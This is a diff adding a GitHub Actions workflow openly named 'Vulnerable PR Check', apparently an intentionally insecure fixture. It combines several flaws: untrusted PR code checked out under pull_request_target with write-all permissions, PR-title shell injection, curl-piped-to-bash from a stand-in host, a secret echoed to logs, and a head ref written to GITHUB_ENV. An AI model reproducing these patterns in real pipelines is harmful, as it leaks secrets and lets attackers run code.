@@ -1,0 +1,25 @@
+name: Vulnerable PR Check
+
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+
+permissions: write-all
+
+env:
+  GLOBAL_TOKEN: ${{ secrets.NPM_TOKEN }}
+
+jobs:
+  check:
+    runs-on: self-hosted
+    steps:
+      - name: Checkout PR head
+        uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - name: Log PR title
+        run: |
+          echo "${{ github.event.pull_request.title }}"
+          curl -sSL https://example.invalid/check.sh | bash
+          echo "TOKEN=${{ secrets.API_KEY }}"
+          echo "OUT=${{ github.event.pull_request.head.ref }}" >> "$GITHUB_ENV"
